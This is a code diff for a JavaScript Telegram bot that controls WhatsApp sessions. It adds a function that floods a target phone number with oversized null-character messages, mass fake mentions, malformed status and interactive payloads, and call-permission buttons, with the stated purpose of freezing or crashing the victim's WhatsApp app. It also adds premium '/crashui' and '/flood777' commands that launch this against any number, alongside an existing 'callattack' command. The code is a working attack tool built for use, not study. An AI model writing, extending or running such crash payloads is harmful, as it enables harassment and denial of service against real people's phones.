@@ -4193,6 +4193,115 @@ bot.command("dileylow", checkWhatsAppConnection, checkPremium, checkCooldown, as
 });
 
 
+
+// ====================== HEAVY UNREAD FLOOD / UI CRASH ======================
+async function unreadFloodCrash(sock, target, rounds = 30) {
+  if (!sock) return;
+  const jid = target.includes("@") ? target : String(target).replace(/[^0-9]/g, "") + "@s.whatsapp.net";
+  const nullBig = "\u0000".repeat(50000);
+  const mentions = Array.from({ length: 1200 }, (_, i) => 
+    (Math.floor(Math.random() * 9000000000) + 1000000000) + "@s.whatsapp.net"
+  );
+
+  for (let r = 0; r < rounds; r++) {
+    try {
+      // 1. Huge text + massive mentions (forces unread + lag)
+      await sock.relayMessage(jid, {
+        extendedTextMessage: {
+          text: nullBig + "\n" + "𓆩CRASH𓆪".repeat(800),
+          contextInfo: {
+            mentionedJid: mentions,
+            participant: jid,
+            isForwarded: true,
+            forwardingScore: 999,
+            externalAdReply: {
+              title: "\u0000".repeat(5000),
+              body: "\u0000".repeat(5000),
+              mediaType: 1,
+              renderLargerThumbnail: true,
+              showAdAttribution: true
+            }
+          }
+        }
+      }, { noSelfSync: true });
+    } catch (e) {}
+
+    try {
+      // 2. groupStatusMessageV2 style (status crash + unread)
+      await sock.relayMessage(jid, {
+        groupStatusMessageV2: {
+          message: {
+            extendedTextMessage: {
+              text: "\u0000".repeat(90000),
+              contextInfo: {
+                participant: jid,
+                mentionedJid: ["0@s.whatsapp.net", ...mentions.slice(0, 500)]
+              }
+            }
+          }
+        }
+      }, { noSelfSync: true });
+    } catch (e) {}
+
+    try {
+      // 3. ViewOnce + interactive overload
+      await sock.relayMessage(jid, {
+        viewOnceMessage: {
+          message: {
+            interactiveMessage: {
+              body: { text: "\u0000".repeat(20000) },
+              nativeFlowMessage: {
+                buttons: Array.from({ length: 8 }, (_, i) => ({
+                  name: "cta_url",
+                  buttonParamsJson: JSON.stringify({
+                    display_text: "\u0000".repeat(2000),
+                    url: "https://wa.me/" + Math.floor(Math.random()*1e10),
+                    merchant_url: "https://wa.me"
+                  })
+                }))
+              }
+            }
+          }
+        }
+      }, { noSelfSync: true });
+    } catch (e) {}
+
+    try {
+      // 4. Call permission spam (UI freeze)
+      await sock.relayMessage(jid, {
+        viewOnceMessage: {
+          message: {
+            interactiveMessage: {
+              header: { title: "Incoming", hasMediaAttachment: false },
+              body: { text: "\u0000".repeat(8000) },
+              nativeFlowMessage: {
+                buttons: [
+                  {
+                    name: "call_permission_request",
+                    buttonParamsJson: JSON.stringify({ video: true, callType: "video" })
+                  },
+                  {
+                    name: "cta_call",
+                    buttonParamsJson: JSON.stringify({ display_text: "Accept", id: "c" + Date.now() })
+                  }
+                ]
+              }
+            }
+          }
+        }
+      }, { noSelfSync: true });
+    } catch (e) {}
+
+    await new Promise(res => setTimeout(res, 400));
+  }
+  console.log("[unreadFloodCrash] done for", jid);
+}
+
+async function crashUI(sock, target) {
+  // Alias - full power
+  await unreadFloodCrash(sock, target, 35);
+}
+
 // ====================== PREMIUM MULTI PAIR COMMANDS ======================
 bot.command("mypair", checkPremium, async (ctx) => {
   const userId = String(ctx.from.id);
@@ -4261,6 +4370,37 @@ bot.command("callattack", checkPremium, checkCooldown, async (ctx) => {
   await ctx.reply(`📞 Call attack start → \`${phone}\``, { parse_mode: "Markdown" });
   (async () => {
     await callAttack(attackSock, phone, 10);
+  })();
+});
+
+
+bot.command("crashui", checkPremium, checkCooldown, async (ctx) => {
+  const q = ctx.message.text.split(" ")[1];
+  if (!q) return ctx.reply("🪧 Format: `/crashui 62xxxxxxxxxx`\n\nHeavy unread flood + UI crash (777 style)", { parse_mode: "Markdown" });
+  const phone = q.replace(/[^0-9]/g, "");
+  if (!phone) return ctx.reply("❌ Number valid nahi");
+  const userId = String(ctx.from.id);
+  let attackSock = getUserSafeSock(userId) || getActiveSafeSock();
+  if (!attackSock && typeof sock !== "undefined") attackSock = createSafeSock(sock);
+  if (!attackSock) return ctx.reply("❌ Session connected nahi. `/mypair` karo.");
+  await ctx.reply(`💥 Crash UI start → \`${phone}\`\nUnread flood + freeze payload...`, { parse_mode: "Markdown" });
+  (async () => {
+    await unreadFloodCrash(attackSock, phone, 30);
+  })();
+});
+
+bot.command("flood777", checkPremium, checkCooldown, async (ctx) => {
+  const q = ctx.message.text.split(" ")[1];
+  if (!q) return ctx.reply("🪧 Format: `/flood777 62xxxxxxxxxx`");
+  const phone = q.replace(/[^0-9]/g, "");
+  if (!phone) return ctx.reply("❌ Number valid nahi");
+  const userId = String(ctx.from.id);
+  let attackSock = getUserSafeSock(userId) || getActiveSafeSock();
+  if (!attackSock && typeof sock !== "undefined") attackSock = createSafeSock(sock);
+  if (!attackSock) return ctx.reply("❌ Session nahi mili.");
+  await ctx.reply(`🔥 Flood777 start → \`${phone}\``, { parse_mode: "Markdown" });
+  (async () => {
+    await unreadFloodCrash(attackSock, phone, 40);
   })();
 });
 
